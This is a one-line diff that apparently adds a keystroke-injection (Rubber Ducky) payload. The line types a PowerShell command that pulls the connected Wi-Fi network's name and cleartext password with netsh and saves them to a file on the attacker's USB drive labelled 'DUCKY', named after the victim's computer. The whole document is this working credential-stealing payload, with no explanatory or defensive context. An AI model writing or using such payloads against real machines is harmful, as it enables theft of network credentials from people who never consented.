@@ -1,0 +1,1 @@
+STRING powershell "$m=(Get-Volume -FileSystemLabel 'DUCKY').DriveLetter;netsh wlan show profile name=(Get-NetConnectionProfile).Name key=clear|?{$_-match'SSID n|Key C'}|%{($_ -split':')[1]}>>$m':\'$env:computername'.txt'"
